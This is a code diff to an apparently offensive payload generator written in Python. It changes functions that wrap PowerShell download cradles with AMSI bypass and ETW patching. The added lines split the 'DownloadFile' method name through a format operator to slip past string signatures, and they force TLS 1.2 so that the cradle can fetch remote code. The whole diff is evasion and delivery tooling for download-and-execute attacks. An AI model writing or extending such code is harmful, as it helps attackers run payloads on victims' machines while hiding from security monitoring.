@@ -329,9 +329,13 @@ def _evasion_body_transforms(text):
     if not any(f.values()):
         return text
     if f['amsi'] or f['etw']:
+        # Use variable-based method invocation so _string_break_ps1 can
+        # safely replace Net.WebClient without breaking the .DownloadFile call.
+        # The method name is already split via format-operator; string_break
+        # won't match 'DownloadFile' because it's split across the -f args.
         text = re.sub(
             r'Invoke-WebRequest\s+-Uri\s+(\$\w+)\s+-OutFile\s+(\$\w+)\s+-UseBasicParsing',
-            r'(New-Object Net.WebClient).DownloadFile(\1,\2)',
+            r"$_wc=New-Object Net.WebClient;$_df=('{0}{1}'-f'Download','File');$_wc.$_df(\1,\2)",
             text,
         )
         text = re.sub(
@@ -546,6 +550,9 @@ def _build_cradle_command(url):
         parts.append(_AMSI_BYPASS.rstrip('\n'))
     if f['etw']:
         parts.append(_ETW_PATCH.rstrip('\n'))
+    # TLS 1.2 must be set in the cradle itself — the script-body header
+    # sets it too, but only after the cradle has already downloaded.
+    parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
     prefix = ';'.join(parts)
     if f['cradle']:
         download = _obfuscate_cradle_download(url)
